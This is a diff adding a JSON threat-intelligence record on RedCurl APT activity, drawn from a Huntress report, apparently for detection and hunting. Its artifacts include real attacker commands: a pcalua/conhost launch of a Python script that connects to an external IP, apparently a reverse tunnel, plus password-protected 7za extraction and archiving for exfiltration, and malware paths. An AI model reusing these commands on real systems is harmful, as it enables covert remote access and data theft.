@@ -1,0 +1,79 @@
+{
+ "id": "2025-03-03-huntress-hunt-for-redcurl-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Hunt for RedCurl | Huntress",
+ "url": "https://www.huntress.com/blog/the-hunt-for-redcurl-2",
+ "published": "2025-03-03",
+ "summary": "Huntress discovered RedCurl activity across several organizations in Canada going back to 2023. Learn more about how this APT operates and how they aim to remain undetected while exfiltrating sensitive data.",
+ "techniques": [
+  "T1070"
+ ],
+ "cves": [
+  "CVE-2025-26399"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\ProgramData\\7za.exe\" x -aoa -pdQEXZCJd<redacted> revtun3ag.tmp -oC:\\ProgramData\\ControlsUp",
+   "program": "7za.exe",
+   "truncated": true,
+   "section": "RedCurl Tradecraft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "pcalua.exe -a conhost.exe -c --headless C:\\ProgramData\\ControlsUp\\python.exe C:\\ProgramData\\ControlsUp\\cl\\cl.py --s 188.130.207.253 --p 10310",
+   "program": "pcalua.exe",
+   "section": "RedCurl Tradecraft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\ProgramData\\7za.exe\" a -pgdxx38a6SVd<redacted> -mhe=on -v50m -sdel -y temp17000c\\<redacted>_rt3_22169.tmp temp1321",
+   "program": "7za.exe",
+   "truncated": true,
+   "section": "RedCurl Tradecraft"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\pcalua.exe",
+   "section": "Scheduled Task 1"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\config\\systemprofile\\AppData\\Local\\Multimedia\\mx0342315bc04edd2c.exe",
+   "section": "Scheduled Task 1"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\ProgramData\\7za.exe\" x -aoa -p<redacted> revtun3ag.tmp -oC:\\ProgramData\\ControlsUp",
+   "program": "7za.exe",
+   "truncated": true,
+   "section": "Scheduled Task 1"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\config\\systemprofile\\AppData\\Local\\WCM\\mbda76918700ee0725.exe",
+   "section": "Scheduled Task 2"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\DiskCleanup\\om6db9110b3989a881.exe",
+   "section": "Scheduled Task 5"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\config\\systemprofile\\AppData\\Local\\USB\\qpybfa6a97da7711221.exe",
+   "section": "Scheduled Task 6"
+  }
+ ]
+}
